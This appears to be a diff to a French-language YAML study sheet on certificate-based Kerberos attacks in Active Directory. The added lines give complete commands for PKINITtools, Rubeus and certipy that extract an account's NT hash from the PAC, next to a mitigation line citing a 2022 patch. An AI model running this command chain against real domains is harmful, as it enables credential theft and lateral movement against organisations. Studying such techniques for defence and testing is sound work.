@@ -36,5 +36,7 @@ sections:
       - "**Parade** : correctif de novembre 2022 (CVE-2022-37966) — le bloc part en AES, indéchiffrable."
   - titre: Outils
     points:
-      - "`gettgtpkinit.py -pfx-base64 ... domaine/user` puis `getnthash.py domaine/user` (PKINITtools)."
-      - "`Rubeus.exe asktgt /user:user /certificate:cert.pfx /getcredentials` fait la chaîne complète."
+
+      - "`gettgtpkinit.py -cert-pfx cert.pfx -pfx-pass mdp domaine.lab/utilisateur utilisateur.ccache` (dirkjanm/PKINITtools) — l'outil affiche la clé AS-REP ; `export KRB5CCNAME=utilisateur.ccache`."
+      - "`getnthash.py domaine.lab/utilisateur -key <clé_AS-REP>` — demande U2U à soi-même : le PAC contient le hash NT (avant le correctif de novembre 2022, bloc chiffré en DES-CRC)."
+      - "En une commande : `Rubeus.exe asktgt /user:utilisateur /domain:domaine.lab /dc:dc01.domaine.lab /certificate:cert.pfx /password:mdp /getcredentials /ptt` ; ou `certipy auth -pfx utilisateur.pfx -dc-ip 10.0.0.10`, qui fait la même chaîne."
